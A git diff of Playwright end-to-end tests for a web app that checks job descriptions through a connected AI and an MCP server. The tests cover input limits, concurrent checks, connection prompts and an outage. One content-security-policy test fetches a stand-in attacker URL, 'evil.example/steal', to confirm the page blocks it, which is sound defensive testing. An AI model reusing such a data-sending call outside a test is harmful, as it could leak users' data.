@@ -2,6 +2,9 @@ import AxeBuilder from '@axe-core/playwright';
 import { expect, test, type Page } from '@playwright/test';
 import { installWallet, REQUEST } from './wallet.ts';
 
+// The server limits calls by address, so each test comes from an address of its own, as visitors do.
+test.beforeEach(({ context }) => context.setExtraHTTPHeaders({ 'x-real-ip': `test-${crypto.randomUUID()}` }));
+
 async function ask(page: Page, question: string) {
   const chat = page.getByRole('region', { name: 'Fit report and questions' });
   await chat.getByRole('textbox').fill(question);
@@ -86,4 +89,61 @@ test('the discovery documents point to the MCP server', async ({ request, baseUR
   const card = await request.get(catalog.entries[0].url);
   expect(card.headers()['content-type']).toContain('application/mcp-server-card+json');
   expect((await card.json()).remotes[0].url).toBe(`${baseURL}/api/mcp`);
+});
+
+test('a post over the limit is kept whole and explained, not cut', async ({ page }) => {
+  await installWallet(page);
+  await page.goto('/');
+  const field = page.getByLabel('Job description');
+  const post = `${'We need Python. '.repeat(600)}Kubernetes is a must.`;
+  await field.fill(post);
+  await expect(page.getByText(/has 9,6\d\d characters, and the limit is 8,000/)).toBeVisible();
+  await page.getByRole('button', { name: 'Check the fit' }).click();
+  await expect(field).toBeFocused();
+  await expect(field).toHaveValue(post);
+  await expect(page.locator('.chat .aic-question')).toHaveCount(0);
+  await field.fill('We need Python and Kubernetes.');
+  await page.getByRole('button', { name: 'Check the fit' }).click();
+  await expect(page.getByRole('region', { name: 'Requirements checked' })).toBeVisible();
+});
+
+test('a second check during an answer takes its place', async ({ page }) => {
+  await installWallet(page);
+  await page.goto('/');
+  await page.getByLabel('Job description').fill('Slow post: we need Python and Rust.');
+  await page.getByRole('button', { name: 'Check the fit' }).click();
+  await expect(page.locator('.chat .aic-question')).toHaveCount(1);
+  await expect(await checkSample(page)).toHaveCount(1);
+  await expect(page.getByText('Rust is a gap.')).toHaveCount(1);
+  await page.waitForTimeout(4500); // Past the moment the first answer would have come.
+  await expect(page.getByRole('region', { name: 'Requirements checked' })).toHaveCount(1);
+});
+
+test('without an AI connected, the check waits and the page offers ways to connect', async ({ page }) => {
+  await page.goto('/');
+  const report = await checkSample(page);
+  await expect(page.getByText('Your question is ready. Connect your AI to see the answer.')).toBeVisible();
+  await expect(page.getByRole('button', { name: /Continue with OpenRouter/ })).toBeVisible();
+  await expect(report).toHaveCount(0);
+});
+
+test('when the MCP server is down, the page says so and draws no report', async ({ page }) => {
+  await page.route('**/api/mcp', (route) => route.fulfill({ status: 503, body: '' }));
+  await installWallet(page);
+  await page.goto('/');
+  const report = await checkSample(page);
+  await expect(page.getByRole('alert').getByText('tools are not responding')).toBeVisible();
+  await expect(page.getByRole('button', { name: 'Try again' })).toBeVisible();
+  await expect(report).toHaveCount(0);
+});
+
+test('the page may only send data to the hosts it names', async ({ page }) => {
+  await page.goto('/');
+  const reach = (url: string) => page.evaluate((target) => new Promise<boolean>((resolve) => {
+    document.addEventListener('securitypolicyviolation', () => resolve(false), { once: true });
+    fetch(target, { mode: 'no-cors' }).then(() => resolve(true), () => setTimeout(resolve, 200, true));
+  }), url);
+  await page.route('https://**', (route) => route.fulfill({ body: '' }));
+  expect(await reach('https://evil.example/steal')).toBe(false);
+  expect(await reach('https://openrouter.ai/api/v1/models')).toBe(true);
 });
